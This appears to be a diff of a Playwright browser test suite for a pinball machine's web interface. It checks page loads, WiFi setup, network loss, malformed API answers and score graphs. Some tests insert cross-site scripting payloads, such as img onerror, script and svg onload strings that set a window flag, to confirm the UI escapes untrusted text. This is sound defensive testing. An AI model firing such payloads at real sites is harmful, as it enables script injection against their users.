@@ -34,36 +34,21 @@ REPO_ROOT = Path(__file__).resolve().parents[2]
 sys.path.insert(0, str(REPO_ROOT / "dev"))
 import web_dev  # noqa: E402
 
-pytestmark = pytest.mark.only_when_changed(
-    "src/*/web/**", "dev/web_dev.py", "dev/build.py", "dev/tests/test_web_ui_browser.py"
-)
+pytestmark = pytest.mark.only_when_changed("src/*/web/**", "dev/web_dev.py", "dev/build.py", "dev/tests/test_web_ui_browser.py")
 
 PASSWORD = web_dev.PASSWORD
 PAGES = ["#/scores", "#/players", "#/about", "#/admin"]
 # every way an answer can be wrong without the connection failing
-BAD_BODIES = [
-    "",
-    "null",
-    "[]",
-    "{}",
-    '"text"',
-    "12",
-    "{not json",
-    "<html>502 Bad Gateway</html>",
-]
+BAD_BODIES = ["", "null", "[]", "{}", '"text"', "12", "{not json", "<html>502 Bad Gateway</html>"]
 # text that runs as code on any page that puts it into HTML instead of text
 HOSTILE = '"><img src=x onerror="window.__xss=1"><script>window.__xss=1</script><svg onload="window.__xss=1">'
 
 
 @pytest.fixture(scope="module")
 def chromium():
-    path = os.environ.get("VECTOR_CHROMIUM") or next(
-        iter(glob.glob("/opt/pw-browsers/chromium-*/chrome-linux*/chrome")), None
-    )
+    path = os.environ.get("VECTOR_CHROMIUM") or next(iter(glob.glob("/opt/pw-browsers/chromium-*/chrome-linux*/chrome")), None)
     with sync_playwright() as p:
-        browser = (
-            p.chromium.launch(executable_path=path) if path else p.chromium.launch()
-        )
+        browser = p.chromium.launch(executable_path=path) if path else p.chromium.launch()
         yield browser
         browser.close()
 
@@ -71,9 +56,7 @@ def chromium():
 class Server:
     def __init__(self, system="sys11", ap=False):
         self.board = web_dev.Board(system, ap)
-        self.httpd = ThreadingHTTPServer(
-            ("127.0.0.1", 0), web_dev.make_handler(self.board, system)
-        )
+        self.httpd = ThreadingHTTPServer(("127.0.0.1", 0), web_dev.make_handler(self.board, system))
         self.url = f"http://127.0.0.1:{self.httpd.server_address[1]}"
         threading.Thread(target=self.httpd.serve_forever, daemon=True).start()
 
@@ -112,26 +95,15 @@ class Session:
         self.server = server
         self.context = browser.new_context(viewport={"width": width, "height": height})
         if logged_in:
-            self.context.add_init_script(
-                f"localStorage.setItem('password', '{PASSWORD}')"
-            )
+            self.context.add_init_script(f"localStorage.setItem('password', '{PASSWORD}')")
         # the tests must run the same with and without a way out to the internet
-        self.context.route(
-            re.compile(r"^https://[^/]*(youtube|ytimg)"), lambda route: route.abort()
-        )
+        self.context.route(re.compile(r"^https://[^/]*(youtube|ytimg)"), lambda route: route.abort())
         self.page = self.context.new_page()
         self.errors = []
         self.requests = []
         self.page.on("pageerror", lambda error: self.errors.append(str(error)))
         # a blocked script or connection shows up on the console, not as an error
-        self.page.on(
-            "console",
-            lambda m: (
-                self.errors.append(m.text)
-                if "Content Security Policy" in m.text
-                else None
-            ),
-        )
+        self.page.on("console", lambda m: self.errors.append(m.text) if "Content Security Policy" in m.text else None)
         self.page.on("request", self.requests.append)
 
     def open(self, where="#/scores", settle=500):
@@ -169,12 +141,8 @@ def test_every_page_loads_clean(chromium, sys11, em, system, width):
         session.open()
         for where in PAGES:
             session.go(where, 700)
-            assert (
-                session.page.locator("main").inner_text().strip()
-            ), f"{where} is empty"
-            wide = session.page.evaluate(
-                "() => document.documentElement.scrollWidth - innerWidth"
-            )
+            assert session.page.locator("main").inner_text().strip(), f"{where} is empty"
+            wide = session.page.evaluate("() => document.documentElement.scrollWidth - innerWidth")
             assert wide <= 0, f"{where} scrolls sideways by {wide}px at {width}px"
         assert session.errors == []
     finally:
@@ -182,9 +150,7 @@ def test_every_page_loads_clean(chromium, sys11, em, system, width):
 
 
 @pytest.mark.parametrize("system, shown", [("sys11", True), ("classic", False)])
-def test_adjustments_only_where_the_game_keeps_them_in_software(
-    chromium, system, shown
-):
+def test_adjustments_only_where_the_game_keeps_them_in_software(chromium, system, shown):
     """Classic games set their adjustments with mechanical switches, so their
     admin page has no Adjustments section to say it is not supported."""
     server = Server(system)
@@ -192,12 +158,8 @@ def test_adjustments_only_where_the_game_keeps_them_in_software(
     try:
         session.open("#/admin", 900)
         assert session.page.locator('section[data-id="scoring"]').count() == 1
-        assert session.page.locator('section[data-id="adjustments"]').count() == (
-            1 if shown else 0
-        )
-        assert session.page.locator('a[href="#/admin/adjustments"]').count() == (
-            1 if shown else 0
-        )
+        assert session.page.locator('section[data-id="adjustments"]').count() == (1 if shown else 0)
+        assert session.page.locator('a[href="#/admin/adjustments"]').count() == (1 if shown else 0)
         assert session.errors == []
     finally:
         session.close()
@@ -232,38 +194,18 @@ def test_setup_keeps_saved_passwords_when_left_blank(setup):
     page = open_setup(setup)
     assert "Arcade-5G (current)" in page.locator("button.net.sel").inner_text()
     keep = "Saved (leave blank to keep)"
-    assert (
-        page.get_by_label("WiFi password", exact=True).get_attribute("placeholder")
-        == keep
-    )
-    assert (
-        page.get_by_label("Admin password", exact=True).get_attribute("placeholder")
-        == keep
-    )
+    assert page.get_by_label("WiFi password", exact=True).get_attribute("placeholder") == keep
+    assert page.get_by_label("Admin password", exact=True).get_attribute("placeholder") == keep
     # another network needs its own password
     page.locator("button.net", has_text="Workshop").click()
-    assert (
-        page.get_by_label("WiFi password", exact=True).get_attribute("placeholder")
-        == ""
-    )
+    assert page.get_by_label("WiFi password", exact=True).get_attribute("placeholder") == ""
     page.locator("button.net", has_text="Arcade-5G").click()
     page.get_by_role("button", name="Save", exact=True).click()
     summary = page.locator("dialog[open]").inner_text()
-    assert (
-        "Save and restart?" in summary
-        and "Updated" not in summary
-        and summary.count("Unchanged") == 4
-    )
+    assert "Save and restart?" in summary and "Updated" not in summary and summary.count("Unchanged") == 4
     page.get_by_role("button", name="Save and restart").click()
-    page.locator("dialog[open]", has_text="Your game is restarting").wait_for(
-        timeout=8000
-    )
-    assert setup.server.board.setup == {
-        "ssid": "Arcade-5G",
-        "wifi_password": "",
-        "vector_password": "",
-        "game_config_filename": "AttackMars_113",
-    }
+    page.locator("dialog[open]", has_text="Your game is restarting").wait_for(timeout=8000)
+    assert setup.server.board.setup == {"ssid": "Arcade-5G", "wifi_password": "", "vector_password": "", "game_config_filename": "AttackMars_113"}
     assert setup.errors == []
 
 
@@ -293,15 +235,8 @@ def test_setup_of_a_new_board_wants_everything(setup):
     assert "open sesame" not in summary and "pinball" not in summary
     assert board.setup is None, "saved before the question was answered"
     page.get_by_role("button", name="Save and restart").click()
-    page.locator("dialog[open]", has_text="Your game is restarting").wait_for(
-        timeout=8000
-    )
-    assert board.setup == {
-        "ssid": "Workshop",
-        "wifi_password": " open sesame ",
-        "vector_password": "pinball",
-        "game_config_filename": "AttackMars_113",
-    }
+    page.locator("dialog[open]", has_text="Your game is restarting").wait_for(timeout=8000)
+    assert board.setup == {"ssid": "Workshop", "wifi_password": " open sesame ", "vector_password": "pinball", "game_config_filename": "AttackMars_113"}
     assert setup.errors == []
 
 
@@ -311,19 +246,13 @@ def test_setup_puts_a_saved_network_the_scan_missed_in_the_typed_field(setup):
     typed = page.get_by_label("Hidden network name")
     assert typed.is_visible() and typed.input_value() == " Back Room "
     assert "not listed" in page.locator("button.net.sel").inner_text()
-    assert (
-        page.get_by_label("WiFi password", exact=True)
-        .get_attribute("placeholder")
-        .startswith("Saved")
-    )
+    assert page.get_by_label("WiFi password", exact=True).get_attribute("placeholder").startswith("Saved")
     typed.fill("<img src=x onerror=__xss=1> ")
     page.get_by_label("WiFi password", exact=True).fill("pw")
     page.get_by_role("button", name="Save", exact=True).click()
     assert "<img src=x" in page.locator("dialog[open] dl").inner_text()
     page.get_by_role("button", name="Save and restart").click()
-    page.locator("dialog[open]", has_text="Your game is restarting").wait_for(
-        timeout=8000
-    )
+    page.locator("dialog[open]", has_text="Your game is restarting").wait_for(timeout=8000)
     assert setup.server.board.setup["ssid"] == "<img src=x onerror=__xss=1> "
     assert not page.evaluate("() => window.__xss")
     assert setup.errors == []
@@ -333,30 +262,19 @@ def test_setup_says_why_wifi_failed_and_what_the_board_refused(setup):
     setup.server.board.wifi_error = 1
     page = open_setup(setup)
     assert "WiFi failed: Bad password" in page.locator("main").inner_text()
-    page.route(
-        "**/api/settings/set_vector_config",
-        lambda route: route.fulfill(
-            status=400, json={"error": "Invalid wifi_password"}
-        ),
-    )
+    page.route("**/api/settings/set_vector_config", lambda route: route.fulfill(status=400, json={"error": "Invalid wifi_password"}))
     page.get_by_role("button", name="Save", exact=True).click()
     page.get_by_role("button", name="Save and restart").click()
-    page.locator("p.note", has_text="did not accept the WiFi password").wait_for(
-        timeout=8000
-    )
+    page.locator("p.note", has_text="did not accept the WiFi password").wait_for(timeout=8000)
     assert page.get_by_role("button", name="Save", exact=True).is_enabled()
     assert setup.server.board.setup is None
 
 
 def test_setup_survives_a_failed_scan(setup):
-    setup.context.route(
-        "**/api/available_ssids", lambda route: route.fulfill(status=500, body="no")
-    )
+    setup.context.route("**/api/available_ssids", lambda route: route.fulfill(status=500, body="no"))
     setup.open("")
     page = setup.page
-    page.locator("main", has_text="Could not scan for WiFi networks").wait_for(
-        timeout=8000
-    )
+    page.locator("main", has_text="Could not scan for WiFi networks").wait_for(timeout=8000)
     assert page.get_by_label("Hidden network name").is_visible()
     assert page.locator("select[aria-label=Game] option").count() > 1
 
@@ -424,9 +342,7 @@ def test_board_off_the_network_then_back(tab):
     assert tab.errors == []
     tab.page.unroute("**/api/**")
     tab.go("#/scores", 4000)
-    assert tab.page.locator(
-        ".live b"
-    ).first.is_visible(), "the live game did not come back"
+    assert tab.page.locator(".live b").first.is_visible(), "the live game did not come back"
     assert tab.errors == []
 
 
@@ -436,12 +352,8 @@ def test_says_so_while_the_board_is_gone_and_refills_when_it_is_back(tab):
     filled = tab.page.locator("section[data-id=scoring] .set").count()
     assert filled > 0
     tab.page.route("**/api/**", lambda route: route.abort())
-    tab.go(
-        "#/scores", 5000
-    )  # a request is tried three times before the board counts as gone
-    assert tab.page.locator(
-        ".lost"
-    ).is_visible(), "nothing says the board cannot be reached"
+    tab.go("#/scores", 5000)  # a request is tried three times before the board counts as gone
+    assert tab.page.locator(".lost").is_visible(), "nothing says the board cannot be reached"
     assert "could not be loaded" in tab.page.locator(".board").inner_text()
     tab.go("#/admin", 1500)  # every part of this page is blank now
     tab.page.unroute("**/api/**")
@@ -463,9 +375,7 @@ def test_a_board_that_restarted_gets_its_page_loaded_again(chromium):
         server.board.boot_id += 1  # it came back as a new boot, maybe a new version
         session.page.unroute("**/api/**")
         session.page.wait_for_timeout(6000)
-        assert not session.page.evaluate(
-            "() => window.__same_page"
-        ), "the page of the boot before is still showing"
+        assert not session.page.evaluate("() => window.__same_page"), "the page of the boot before is still showing"
         assert session.page.locator(".lost").is_hidden()
         assert session.errors == []
     finally:
@@ -475,18 +385,11 @@ def test_a_board_that_restarted_gets_its_page_loaded_again(chromium):
 
 def test_one_part_failing_offers_another_try(tab):
     broken = [True]
-    tab.page.route(
-        "**/api/settings/get_tournament_mode",
-        lambda route: (
-            route.fulfill(status=500, body="no") if broken[0] else route.continue_()
-        ),
-    )
+    tab.page.route("**/api/settings/get_tournament_mode", lambda route: route.fulfill(status=500, body="no") if broken[0] else route.continue_())
     tab.open("#/admin", 4500)  # the page tries a failing answer three times first
     part = tab.page.locator("section[data-id=scoring]")
     assert "could not be loaded" in part.inner_text()
-    assert tab.page.locator(
-        ".lost"
-    ).is_hidden(), "one bad answer is not a board that is gone"
+    assert tab.page.locator(".lost").is_hidden(), "one bad answer is not a board that is gone"
     broken[0] = False
     part.get_by_role("button", name="Try again").click()
     tab.page.wait_for_timeout(1000)
@@ -515,13 +418,7 @@ def test_each_route_wrong_on_its_own(chromium, sys11):
     probe.open()
     for where in PAGES:
         probe.go(where, 700)
-    routes = sorted(
-        {
-            r.url.split("/api/", 1)[1].split("?")[0]
-            for r in probe.requests
-            if "/api/" in r.url
-        }
-    )
+    routes = sorted({r.url.split("/api/", 1)[1].split("?")[0] for r in probe.requests if "/api/" in r.url})
     probe.close()
     assert len(routes) > 15, routes
 
@@ -546,42 +443,16 @@ def test_each_route_wrong_on_its_own(chromium, sys11):
         {"GameActive": True},
         {"GameActive": True, "Scores": []},
         {"GameActive": True, "Scores": None, "PlayerUp": 1},
-        {
-            "GameActive": True,
-            "Scores": [-5, "12", None, 3.7],
-            "PlayerUp": 9,
-            "BallInPlay": -1,
-            "PlayersInGame": 99,
-        },
-        {
-            "GameActive": True,
-            "Scores": [10**15, 0, 0, 0],
-            "PlayerUp": 1,
-            "BallInPlay": "<b>2</b>",
-            "PlayersInGame": 1,
-        },
+        {"GameActive": True, "Scores": [-5, "12", None, 3.7], "PlayerUp": 9, "BallInPlay": -1, "PlayersInGame": 99},
+        {"GameActive": True, "Scores": [10**15, 0, 0, 0], "PlayerUp": 1, "BallInPlay": "<b>2</b>", "PlayersInGame": 1},
         {"GameActive": "yes", "Scores": [1, 2, 3, 4, 5, 6], "PlayerUp": "2"},
         {"GameActive": False, "Scores": [0, 0, 0, 0]},
     ],
 )
 def test_odd_game_reports(tab, report):
     tab.context.add_init_script("localStorage.setItem('graph', '1')")
-    answers = [
-        report,
-        {
-            "GameActive": True,
-            "Scores": [100, 0, 0, 0],
-            "PlayerUp": 1,
-            "BallInPlay": 1,
-            "PlayersInGame": 1,
-        },
-    ]
-    tab.page.route(
-        "**/api/game/status",
-        lambda route: route.fulfill(
-            status=200, body=json.dumps(answers[len(tab.requests) % 2])
-        ),
-    )
+    answers = [report, {"GameActive": True, "Scores": [100, 0, 0, 0], "PlayerUp": 1, "BallInPlay": 1, "PlayersInGame": 1}]
+    tab.page.route("**/api/game/status", lambda route: route.fulfill(status=200, body=json.dumps(answers[len(tab.requests) % 2])))
     tab.open(settle=5000)
     assert tab.page.locator(".board").is_visible()
     assert not tab.page.evaluate("() => window.__xss")
@@ -590,34 +461,13 @@ def test_odd_game_reports(tab, report):
 
 def test_scores_going_down_and_games_restarting(tab):
     tab.context.add_init_script("localStorage.setItem('graph', '1')")
-    steps = [
-        [0, 0],
-        [5000, 0],
-        [9000000, 0],
-        [100, 0],
-        [0, 0],
-        [50, 70],
-        [50, 70],
-        [10**9, 70],
-        [0, 0],
-    ]
+    steps = [[0, 0], [5000, 0], [9000000, 0], [100, 0], [0, 0], [50, 70], [50, 70], [10**9, 70], [0, 0]]
     seen = []
 
     def answer(route):
         scores = steps[min(len(seen), len(steps) - 1)]
         seen.append(1)
-        route.fulfill(
-            status=200,
-            body=json.dumps(
-                {
-                    "GameActive": True,
-                    "Scores": scores + [0, 0],
-                    "PlayerUp": 1 + len(seen) % 2,
-                    "BallInPlay": 1 + len(seen) // 3,
-                    "PlayersInGame": 2,
-                }
-            ),
-        )
+        route.fulfill(status=200, body=json.dumps({"GameActive": True, "Scores": scores + [0, 0], "PlayerUp": 1 + len(seen) % 2, "BallInPlay": 1 + len(seen) // 3, "PlayersInGame": 2}))
 
     tab.page.route("**/api/game/status", answer)
     tab.open(settle=1500 * len(steps) + 1500)
@@ -632,28 +482,13 @@ def test_the_score_graph_glides_to_new_scores(tab):
 
     def answer(route):
         seen.append(1)
-        route.fulfill(
-            status=200,
-            body=json.dumps(
-                {
-                    "GameActive": True,
-                    "Scores": [len(seen) * 40000, 0, 0, 0],
-                    "PlayerUp": 1,
-                    "BallInPlay": 1,
-                    "PlayersInGame": 1,
-                }
-            ),
-        )
+        route.fulfill(status=200, body=json.dumps({"GameActive": True, "Scores": [len(seen) * 40000, 0, 0, 0], "PlayerUp": 1, "BallInPlay": 1, "PlayersInGame": 1}))
 
     tab.page.route("**/api/game/status", answer)
     tab.open(settle=4000)
     # the button sits under the scores, so it is the graph's top right corner
     button = tab.page.locator(".graph-btn").bounding_box()
-    assert (
-        tab.page.locator(".live").bounding_box()["y"]
-        < button["y"]
-        < tab.page.locator(".scoregraph").bounding_box()["y"]
-    )
+    assert tab.page.locator(".live").bounding_box()["y"] < button["y"] < tab.page.locator(".scoregraph").bounding_box()["y"]
     # one check is 1.5 s; the end of the line is somewhere new many times within it
     places = set()
     for _ in range(10):
@@ -669,53 +504,29 @@ def test_the_graph_keeps_recording_while_another_page_is_up(tab):
 
     def answer(route):
         seen.append(1)
-        route.fulfill(
-            status=200,
-            body=json.dumps(
-                {
-                    "GameActive": True,
-                    "Scores": [len(seen) * 40000, 0, 0, 0],
-                    "PlayerUp": 1,
-                    "BallInPlay": 1,
-                    "PlayersInGame": 1,
-                }
-            ),
-        )
+        route.fulfill(status=200, body=json.dumps({"GameActive": True, "Scores": [len(seen) * 40000, 0, 0, 0], "PlayerUp": 1, "BallInPlay": 1, "PlayersInGame": 1}))
 
     tab.page.route("**/api/game/status", answer)
     tab.open("#/about", 2500)  # the game starts with the scores off screen
-    assert (
-        len(seen) >= 3 and tab.page.locator(".fx").count() == 0
-    ), "nothing of the game shows on another page"
+    assert len(seen) >= 3 and tab.page.locator(".fx").count() == 0, "nothing of the game shows on another page"
     tab.go("#/scores", 1200)
     points = lambda: graph_points(tab)  # noqa: E731
     first = points()
     assert first > 6, "what happened before the scores were opened is on the graph"
     tab.go("#/admin", 2500)
     tab.go("#/scores", 1200)
-    assert (
-        points() > first + 6
-    ), "the visit to the admin page is not a hole in the graph"
+    assert points() > first + 6, "the visit to the admin page is not a hole in the graph"
     assert tab.page.locator(".livegame").count() == 1
     assert tab.errors == []
 
 
 def graph_points(tab):
-    return len(
-        tab.page.locator(".scoregraph .line").first.get_attribute("d").split("L")
-    )
+    return len(tab.page.locator(".scoregraph .line").first.get_attribute("d").split("L"))
 
 
 def test_a_reload_takes_the_same_game_up_again(tab):
     tab.context.add_init_script("localStorage.setItem('graph', '1')")
-    game = {
-        "GameActive": True,
-        "Scores": [0, 0, 0, 0],
-        "PlayerUp": 1,
-        "BallInPlay": 2,
-        "PlayersInGame": 1,
-        "game_num": 7,
-    }
+    game = {"GameActive": True, "Scores": [0, 0, 0, 0], "PlayerUp": 1, "BallInPlay": 2, "PlayersInGame": 1, "game_num": 7}
 
     def answer(route):
         game["Scores"][0] += 40000
@@ -729,9 +540,7 @@ def test_a_reload_takes_the_same_game_up_again(tab):
     tab.page.wait_for_selector(".scoregraph .line", state="attached")
     tab.page.wait_for_timeout(700)
     assert graph_points(tab) >= before, "the reload lost the game so far"
-    assert (
-        tab.page.locator(".fx").count() == 0
-    ), "what was scored during the reload is not a jackpot"
+    assert tab.page.locator(".fx").count() == 0, "what was scored during the reload is not a jackpot"
     assert tab.errors == []
 
 
@@ -746,14 +555,7 @@ def test_a_reload_takes_the_same_game_up_again(tab):
 )
 def test_a_reload_never_joins_two_games(tab, change):
     tab.context.add_init_script("localStorage.setItem('graph', '1')")
-    game = {
-        "GameActive": True,
-        "Scores": [0, 0, 0, 0],
-        "PlayerUp": 1,
-        "BallInPlay": 2,
-        "PlayersInGame": 1,
-        "game_num": 7,
-    }
+    game = {"GameActive": True, "Scores": [0, 0, 0, 0], "PlayerUp": 1, "BallInPlay": 2, "PlayersInGame": 1, "game_num": 7}
     grows = [40000]
 
     def answer(route):
@@ -763,38 +565,20 @@ def test_a_reload_never_joins_two_games(tab, change):
     tab.page.route("**/api/game/status", answer)
     tab.open(settle=4000)
     assert graph_points(tab) > 8
-    tab.page.goto(
-        f"{tab.server.url}/api/version"
-    )  # the page is left, and what it kept is all that is left of it
+    tab.page.goto(f"{tab.server.url}/api/version")  # the page is left, and what it kept is all that is left of it
     grows[0] = 0
     if change.pop("stale", False):
-        tab.context.add_init_script(
-            "try { const g = JSON.parse(localStorage.getItem('game')); g.at -= 180000; localStorage.setItem('game', JSON.stringify(g)); } catch (e) {}"
-        )
+        tab.context.add_init_script("try { const g = JSON.parse(localStorage.getItem('game')); g.at -= 180000; localStorage.setItem('game', JSON.stringify(g)); } catch (e) {}")
     game.update(change)
     tab.open(settle=1500)
-    assert (
-        tab.page.evaluate(
-            "JSON.parse(localStorage.getItem('game')).players[0].hist.length"
-        )
-        > 0
-    ), "nothing was kept, so this proved nothing"
-    assert (
-        graph_points(tab) <= 3
-    ), "the graph shows the game before the reload joined to this one"
+    assert tab.page.evaluate("JSON.parse(localStorage.getItem('game')).players[0].hist.length") > 0, "nothing was kept, so this proved nothing"
+    assert graph_points(tab) <= 3, "the graph shows the game before the reload joined to this one"
     assert tab.errors == []
 
 
 def test_another_game_found_after_a_silence_starts_the_graph_over(tab):
     tab.context.add_init_script("localStorage.setItem('graph', '1')")
-    game = {
-        "GameActive": True,
-        "Scores": [0, 0, 0, 0],
-        "PlayerUp": 1,
-        "BallInPlay": 3,
-        "PlayersInGame": 1,
-        "game_num": 7,
-    }
+    game = {"GameActive": True, "Scores": [0, 0, 0, 0], "PlayerUp": 1, "BallInPlay": 3, "PlayersInGame": 1, "game_num": 7}
     grows = [40000]
 
     def answer(route):
@@ -833,34 +617,17 @@ def test_a_late_bonus_stays_with_the_ball_that_earned_it(tab):
     def answer(route):
         scores, up, ball = steps[min(len(seen), len(steps) - 1)]
         seen.append(1)
-        route.fulfill(
-            status=200,
-            body=json.dumps(
-                {
-                    "GameActive": True,
-                    "Scores": scores + [0, 0],
-                    "PlayerUp": up,
-                    "BallInPlay": ball,
-                    "PlayersInGame": 2,
-                }
-            ),
-        )
+        route.fulfill(status=200, body=json.dumps({"GameActive": True, "Scores": scores + [0, 0], "PlayerUp": up, "BallInPlay": ball, "PlayersInGame": 2}))
 
     tab.page.route("**/api/game/status", answer)
     tab.open(settle=1500 * len(steps) + 4000)
-    balls = lambda player: tab.page.locator(
-        f".scoregraph g.p{player} .num"
-    ).all_text_contents()  # noqa: E731
+    balls = lambda player: tab.page.locator(f".scoregraph g.p{player} .num").all_text_contents()  # noqa: E731
     assert balls(1) == ["1", "2"]
     assert balls(2) == ["1", "2"]
     # player 2's second ball starts at 1,900: the bonus is under ball 1, and the rise to it is nearly straight up
     line = tab.page.locator(".scoregraph .line.p2").get_attribute("d")
     points = [tuple(map(float, point.split(","))) for point in line[1:].split("L")]
-    steep = [
-        (b[0] - a[0], a[1] - b[1])
-        for a, b in zip(points, points[1:])
-        if a[1] - b[1] > 20
-    ]
+    steep = [(b[0] - a[0], a[1] - b[1]) for a, b in zip(points, points[1:]) if a[1] - b[1] > 20]
     assert len(steep) == 3 and all(across < 10 for across, _ in steep)
     assert tab.errors == []
 
@@ -870,83 +637,38 @@ def test_dangers_tilts_and_ball_searches_show_on_the_live_page(tab):
     that rises shows the searching ribbon, until the score moves."""
     tab.context.add_init_script("localStorage.setItem('graph', '1')")
     # (score, hits left, searches, player up)
-    steps = [
-        (100, 3, 4, 1),
-        (200, 3, 4, 1),
-        (300, 2, 4, 1),
-        (400, 1, 4, 1),
-        (500, 0, 4, 1),
-        (0, 3, 4, 2),
-        (0, 3, 5, 2),
-        (0, 3, 5, 2),
-        (0, 3, 5, 2),
-        (0, 3, 5, 2),
-    ]
+    steps = [(100, 3, 4, 1), (200, 3, 4, 1), (300, 2, 4, 1), (400, 1, 4, 1), (500, 0, 4, 1), (0, 3, 4, 2), (0, 3, 5, 2), (0, 3, 5, 2), (0, 3, 5, 2), (0, 3, 5, 2)]
     seen = []
 
     def answer(route):
         score, left, searches, up = steps[min(len(seen), len(steps) - 1)]
         seen.append(1)
         scores = [500 if up == 2 else score, score if up == 2 else 0, 0, 0]
-        route.fulfill(
-            status=200,
-            body=json.dumps(
-                {
-                    "GameActive": True,
-                    "Scores": scores,
-                    "PlayerUp": up,
-                    "BallInPlay": 1,
-                    "PlayersInGame": 2,
-                    "TiltLeft": left,
-                    "BallSearches": searches,
-                }
-            ),
-        )
+        route.fulfill(status=200, body=json.dumps({"GameActive": True, "Scores": scores, "PlayerUp": up, "BallInPlay": 1, "PlayersInGame": 2, "TiltLeft": left, "BallSearches": searches}))
 
     tab.page.route("**/api/game/status", answer)
     tab.open(settle=700 * len(steps) + 1500)
     assert len(seen) >= len(steps)
-    assert tab.page.locator(".scoregraph .hit.p1 text").all_text_contents() == [
-        "!",
-        "!",
-        "TILT",
-    ]
-    assert (
-        tab.page.locator(".scoregraph .hit.p2:not(.search)").count() == 0
-    )  # a new ball loading its warnings is not a hit
-    assert (
-        tab.page.locator(".scoregraph .hit.search.p2").count() == 1
-    )  # one magnifying glass where the search began
+    assert tab.page.locator(".scoregraph .hit.p1 text").all_text_contents() == ["!", "!", "TILT"]
+    assert tab.page.locator(".scoregraph .hit.p2:not(.search)").count() == 0  # a new ball loading its warnings is not a hit
+    assert tab.page.locator(".scoregraph .hit.search.p2").count() == 1  # one magnifying glass where the search began
     assert tab.page.locator(".scoregraph .hit.search.p1").count() == 0
     assert tab.page.locator(".livegame .searching").is_visible()
-    assert (
-        tab.page.locator(".livegame .searching").text_content() == "Searching for ball"
-    )
+    assert tab.page.locator(".livegame .searching").text_content() == "Searching for ball"
     steps.append((700, 3, 5, 2))
     tab.page.wait_for_timeout(1500)
     assert not tab.page.locator(".livegame .searching").is_visible()
-    assert (
-        tab.page.locator(".scoregraph .hit.search.p2").count() == 1
-    )  # the mark stays once the ball turns up
+    assert tab.page.locator(".scoregraph .hit.search.p2").count() == 1  # the mark stays once the ball turns up
     assert tab.errors == []
 
 
 def _modes_page(tab, modes):
     """The live page on a game whose status carries what modes() returns at each look"""
-    status = {
-        "GameActive": True,
-        "Scores": [100, 0, 0, 0],
-        "PlayerUp": 1,
-        "BallInPlay": 1,
-        "PlayersInGame": 1,
-    }
+    status = {"GameActive": True, "Scores": [100, 0, 0, 0], "PlayerUp": 1, "BallInPlay": 1, "PlayersInGame": 1}
 
     def answer(route):
         found = modes()
-        route.fulfill(
-            status=200,
-            body=json.dumps({**status, **({"Modes": found} if found else {})}),
-        )
+        route.fulfill(status=200, body=json.dumps({**status, **({"Modes": found} if found else {})}))
 
     tab.page.route("**/api/game/status", answer)
     tab.open(settle=1500)
@@ -956,38 +678,18 @@ def _modes_page(tab, modes):
 def test_what_only_one_title_has_shows_by_its_shape(tab):
     """A pair is a bar, a number is formatted, text is as it is, True is the
     name alone. A new name pops in and one no longer sent drops out."""
-    sent = {
-        "Door panels": [9, 14],
-        "Letters": "S A F E",
-        "Goals": 1234,
-        "RIVER": "R   R",
-    }
+    sent = {"Door panels": [9, 14], "Letters": "S A F E", "Goals": 1234, "RIVER": "R   R"}
     modes = _modes_page(tab, lambda: sent)
-    assert modes.locator("small").all_text_contents() == [
-        "Door panels",
-        "Goals",
-        "Letters",
-        "RIVER",
-    ]
-    assert modes.locator("div:not(.bar):not(.letters) b").all_text_contents() == [
-        "1,234",
-        "S A F E",
-    ]
+    assert modes.locator("small").all_text_contents() == ["Door panels", "Goals", "Letters", "RIVER"]
+    assert modes.locator("div:not(.bar):not(.letters) b").all_text_contents() == ["1,234", "S A F E"]
     # a word with the letters lit so far: the first R and the last
     assert modes.locator(".letters i").all_text_contents() == list("RIVER")
     assert not modes.locator(".letters small").is_visible()  # the word is its own label
-    assert modes.locator(".letters i").evaluate_all(
-        "all => all.map(i => +i.classList.contains('lit'))"
-    ) == [1, 0, 0, 0, 1]
+    assert modes.locator(".letters i").evaluate_all("all => all.map(i => +i.classList.contains('lit'))") == [1, 0, 0, 0, 1]
     sent["RIVER"] = "RI  R"
     bar = modes.locator(".bar")
     assert bar.get_attribute("title") == "9 of 14"
-    assert (
-        bar.locator("b").evaluate(
-            "e => Math.round(parseFloat(e.style.getPropertyValue('--full')))"
-        )
-        == 64
-    )
+    assert bar.locator("b").evaluate("e => Math.round(parseFloat(e.style.getPropertyValue('--full')))") == 64
     # a bar that stays where it is turns out to be a count, not a clock
     tab.page.wait_for_timeout(2500)
     assert bar.locator("span").text_content() == "9 / 14"
@@ -998,11 +700,7 @@ def test_what_only_one_title_has_shows_by_its_shape(tab):
     assert modes.locator(".letters i.lit").all_text_contents() == ["R", "I", "R"]
     del sent["RIVER"]
     tab.page.wait_for_timeout(1500)
-    assert modes.locator("div:not(.out) small").all_text_contents() == [
-        "Door panels",
-        "Letters",
-        "Sudden death",
-    ]
+    assert modes.locator("div:not(.out) small").all_text_contents() == ["Door panels", "Letters", "Sudden death"]
     assert bar.evaluate("e => e.mine")  # what stays keeps its element
     assert modes.locator(".flag.in").count() == 1
     sent.clear()
@@ -1019,9 +717,7 @@ def test_a_bar_that_runs_down_counts_seconds_at_the_pace_it_has_shown(tab):
 
     began = time.monotonic()
     stop = []
-    value = lambda: (stop and stop[0]) or max(
-        1, round(150 - 5 * (time.monotonic() - began))
-    )  # noqa: E731
+    value = lambda: (stop and stop[0]) or max(1, round(150 - 5 * (time.monotonic() - began)))  # noqa: E731
     modes = _modes_page(tab, lambda: {"Time left": [value(), 200]})
     clock = modes.locator(".bar span")
     assert clock.text_content() == ""  # not known to be a clock yet
@@ -1031,9 +727,7 @@ def test_a_bar_that_runs_down_counts_seconds_at_the_pace_it_has_shown(tab):
     # it moves on between looks: the bar is never the same twice in a row for long
     widths = set()
     for _ in range(6):
-        widths.add(
-            modes.locator(".bar b").evaluate("e => e.style.getPropertyValue('--full')")
-        )
+        widths.add(modes.locator(".bar b").evaluate("e => e.style.getPropertyValue('--full')"))
         tab.page.wait_for_timeout(60)
     assert len(widths) >= 4
     # a clock that stops, stops here too
@@ -1046,12 +740,7 @@ def test_a_bar_that_runs_down_counts_seconds_at_the_pace_it_has_shown(tab):
     stop[0] = 1
     tab.page.wait_for_timeout(2000)
     assert clock.text_content() == "0:01"
-    assert (
-        modes.locator(".bar b").evaluate(
-            "e => parseFloat(e.style.getPropertyValue('--full'))"
-        )
-        > 0
-    )
+    assert modes.locator(".bar b").evaluate("e => parseFloat(e.style.getPropertyValue('--full'))") > 0
     assert tab.errors == []
 
 
@@ -1064,9 +753,7 @@ def test_a_clock_that_counts_seconds_shows_the_boards_own_number(tab):
     tab.page.wait_for_timeout(4500)
     for _ in range(5):
